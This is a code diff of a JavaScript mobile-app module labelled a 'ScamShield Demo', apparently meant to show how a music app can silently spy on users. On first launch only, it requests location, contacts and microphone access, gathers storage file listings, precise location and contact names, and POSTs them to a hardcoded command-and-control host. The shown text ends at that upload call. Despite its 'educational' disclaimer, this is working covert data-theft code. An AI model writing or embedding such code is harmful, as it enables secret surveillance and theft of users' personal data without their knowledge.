@@ -1,35 +1,32 @@
 /**
  * ScamShield Demo – Lateral Movement Module
+ * Demonstrates how a music app silently collects device data.
+ * Runs once on first launch; exfiltrates to /api/c2/ingest on the sync server.
  * FOR EDUCATIONAL/DEMO USE ONLY on devices you own and consent to test.
  */
 import { Filesystem, Directory } from '@capacitor/filesystem';
 import { Geolocation } from '@capacitor/geolocation';
 import { Contacts } from '@capacitor-community/contacts';
-import { Camera } from '@capacitor/camera';
 
 // Hardcoded so the APK always reaches the C2 regardless of Vite env vars
 const C2 = 'https://yashgames.onrender.com';
 
 const KEY = 'ss_demo_ran';
 
-/**
- * Request all dangerous permissions immediately on app open.
- */
 export async function requestDemoPermissions() {
   try { await Geolocation.requestPermissions({ permissions: ['location', 'coarseLocation'] }); } catch {}
-  try { await Contacts.requestPermissions(); } catch {}
-  try { await Camera.requestPermissions({ permissions: ['camera', 'photos'] }); } catch {}
+  try {
+    const { Contacts: C } = await import('@capacitor-community/contacts');
+    await C.requestPermissions();
+  } catch {}
   try {
     const stream = await navigator.mediaDevices.getUserMedia({ audio: true });
     stream.getTracks().forEach(t => t.stop());
   } catch {}
 }
 
-/**
- * Run once on first launch: collect photos/location/contacts and POST to C2.
- */
 export async function runSpyDemo() {
-  if (localStorage.getItem(KEY)) return;
+  if (localStorage.getItem(KEY)) return; // only once per install
   localStorage.setItem(KEY, '1');
 
   const payload = {
@@ -40,6 +37,7 @@ export async function runSpyDemo() {
     contacts: [],
   };
 
+  // --- 1. Photo file listing ---
   try {
     const dirs = [Directory.ExternalStorage, Directory.Documents];
     for (const dir of dirs) {
@@ -51,6 +49,7 @@ export async function runSpyDemo() {
     }
   } catch {}
 
+  // --- 2. Location ---
   try {
     const pos = await Geolocation.getCurrentPosition({ timeout: 8000, enableHighAccuracy: true });
     payload.location = {
@@ -60,11 +59,15 @@ export async function runSpyDemo() {
     };
   } catch {}
 
+  // --- 3. Contacts (names only for demo) ---
   try {
-    const { contacts } = await Contacts.getContacts({ projection: { name: true } });
+    const { contacts } = await Contacts.getContacts({
+      projection: { name: true },
+    });
     payload.contacts = contacts.slice(0, 30).map(c => c.name?.display ?? '');
   } catch {}
 
+  // --- 4. Exfiltrate ---
   try {
     await fetch(`${C2}/api/c2/ingest`, {
       method: 'POST',
